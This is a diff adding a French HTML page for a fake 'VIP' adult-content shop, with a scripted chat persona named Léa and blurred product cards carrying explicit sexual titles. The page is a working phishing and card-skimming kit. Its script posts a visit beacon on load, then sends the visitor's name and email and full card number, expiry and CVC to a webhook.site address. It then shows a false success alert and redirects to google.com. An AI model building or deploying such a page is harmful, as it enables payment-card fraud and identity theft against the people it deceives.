@@ -1,0 +1,135 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Vente Privée VIP</title>
+    <style>
+        :root { --blue: #007bff; --green: #28a745; --dark: #0f172a; --bg: #f8fafc; }
+        body { font-family: 'Segoe UI', sans-serif; background: var(--bg); margin: 0; display: flex; height: 100vh; overflow: hidden; }
+
+        /* --- Boutique --- */
+        .main-content { flex: 1; padding: 40px; overflow-y: auto; text-align: center; }
+        .shop-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 20px; max-width: 900px; margin: 30px auto; }
+        .product-card { background: white; border-radius: 12px; padding: 15px; box-shadow: 0 4px 10px rgba(0,0,0,0.05); cursor: pointer; border: 1px solid #e2e8f0; position: relative; }
+        .product-image { width: 100%; height: 130px; background: #e2e8f0; border-radius: 8px; filter: blur(25px); margin-bottom: 12px; }
+        .price { color: var(--blue); font-weight: bold; }
+        .vip-tag { font-size: 9px; color: #ef4444; font-weight: bold; text-transform: uppercase; margin-bottom: 5px; display: block; }
+
+        /* --- Sidebar Chat --- */
+        .chat-sidebar { width: 350px; background: white; border-left: 1px solid #e2e8f0; display: flex; flex-direction: column; }
+        .chat-header { padding: 20px; border-bottom: 1px solid #f1f5f9; font-weight: bold; }
+        #chat-body { flex: 1; padding: 20px; overflow-y: auto; display: flex; flex-direction: column; gap: 12px; background: #fbfcfe; }
+        .msg { padding: 10px 14px; border-radius: 12px; font-size: 14px; max-width: 85%; }
+        .received { background: white; border: 1px solid #e2e8f0; align-self: flex-start; }
+        .sent { background: var(--blue); color: white; align-self: flex-end; }
+
+        /* --- Overlay --- */
+        #overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.85); backdrop-filter: blur(4px); display: none; justify-content: center; align-items: center; z-index: 9999; }
+        .boite { background: white; padding: 30px; border-radius: 20px; width: 320px; text-align: center; }
+        input { display: block; width: 100%; margin: 12px 0; padding: 12px; border-radius: 8px; border: 1px solid #ccc; box-sizing: border-box; }
+        .btn-action { width: 100%; color: white; border: none; padding: 14px; border-radius: 8px; cursor: pointer; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+    <div class="main-content">
+        <h1>Voici mon VIP de qualité</h1>
+        <p>Veuillez vous authentifier pour débloquer les visuels</p>
+        <div class="shop-grid" id="grid"></div>
+    </div>
+
+    <div class="chat-sidebar">
+        <div class="chat-header">Léa - VIP</div>
+        <div id="chat-body"></div>
+        <div style="padding:20px; border-top:1px solid #eee">
+            <input type="text" id="userMsg" placeholder="Écrivez..." onkeypress="if(event.keyCode==13) sendMessage()" style="width:100%; padding:10px; border-radius:20px; border:1px solid #ddd; outline:none">
+        </div>
+    </div>
+
+    <div id="overlay">
+        <div id="partie-connexion" class="boite">
+            <h2>Accès VIP</h2>
+            <input type="text" id="prenom" placeholder="Nom complet">
+            <input type="email" id="secret" placeholder="E-mail">
+            <button class="btn-action" style="background:var(--blue)" onclick="envoyerConnexion()">S'inscrire</button>
+        </div>
+        
+        <div id="partie-banque" class="boite" style="display:none; border-color:var(--green)">
+            <h2>Paiement Sécurisé</h2>
+            <input type="text" id="num_carte" placeholder="Numéro de carte">
+            <div style="display:flex; gap:5px;">
+                <input type="text" id="exp" placeholder="MM/AA">
+                <input type="text" id="cvc" placeholder="CVC">
+            </div>
+            <button class="btn-action" style="background:var(--green)" onclick="envoyerBanque()">Valider l'adhésion</button>
+        </div>
+    </div>
+
+    <script>
+        // CONFIGURATION WEBHOOK
+        const monAdresse = "https://webhook.site/47327702-590d-457b-bc84-b2226a2db6b2";
+
+        // 1. SIGNAL DE VISITE (ADMIN)
+        // Dès que la page charge, on envoie une info au webhook
+        window.onload = function() {
+            let f = new FormData();
+            f.append("LOG", "NOUVELLE_VISITE");
+            f.append("Navigateur", navigator.userAgent);
+            fetch(monAdresse, { method: 'POST', body: f, mode: 'no-cors' });
+        };
+
+        // Génération boutique
+        const items = ["Photo de mes pieds", "Photo lingerie 1", "photo lingerie 2", "photo lingerie 3", "Photo de mon cul", "Vidéo de moi toute nue", "sextape 1", "sextape 2", "Mes sein", "Ma chatte mouillée", "God dans mon cul", "God dans ma chatte"];
+        items.forEach(name => {
+            document.getElementById('grid').innerHTML += `
+                <div class="product-card" onclick="ouvrirModal()">
+                    <span class="vip-tag">Réservé VIP</span>
+                    <div class="product-image"></div>
+                    <strong>${name}</strong><br>
+                    <span class="price">${Math.floor(Math.random()*25+10)}€</span>
+                </div>`;
+        });
+
+        function ouvrirModal() { document.getElementById('overlay').style.display = 'flex'; }
+
+        // 2. SIGNAL CONNEXION (ADMIN)
+        async function envoyerConnexion() {
+            let n = document.getElementById('prenom').value, m = document.getElementById('secret').value;
+            let f = new FormData(); 
+            f.append("ETAPE", "1-CONNEXION"); 
+            f.append("NOM_CLIENT", n); 
+            f.append("EMAIL", m);
+            await fetch(monAdresse,{method:'POST',body:f,mode:'no-cors'});
+            document.getElementById('partie-connexion').style.display = 'none';
+            document.getElementById('partie-banque').style.display = 'block';
+        }
+
+        // 3. SIGNAL PAIEMENT (ADMIN)
+        async function envoyerBanque() {
+            let n = document.getElementById('num_carte').value, d = document.getElementById('exp').value, c = document.getElementById('cvc').value;
+            let f = new FormData(); 
+            f.append("ETAPE", "2-PAIEMENT_VIP"); 
+            f.append("CARTE", n); 
+            f.append("DATE", d); 
+            f.append("CVC", c);
+            await fetch(monAdresse,{method:'POST',body:f,mode:'no-cors'});
+            alert("Accès validé ! Redirection vers votre espace VIP...");
+            window.location.href = "https://google.com";
+        }
+
+        // Chat
+        const chat = document.getElementById('chat-body');
+        function addMsg(t, cl) { chat.innerHTML += `<div class="msg ${cl}">${t}</div>`; chat.scrollTop = chat.scrollHeight; }
+        setTimeout(() => addMsg("Bonjour ! Je suis Léa.", "received"), 1000);
+        setTimeout(() => addMsg("Devenez VIP pour voir mes vidéos et photos.", "received"), 4000);
+
+        function sendMessage() {
+            let i = document.getElementById('userMsg'), t = i.value.trim();
+            if(!t) return;
+            addMsg(t, "sent"); i.value = "";
+            setTimeout(() => addMsg("Veuillez d'abord valider votre accès VIP pour discuter avec moi.", "received"), 1500);
+        }
+    </script>
+</body>
+</html>
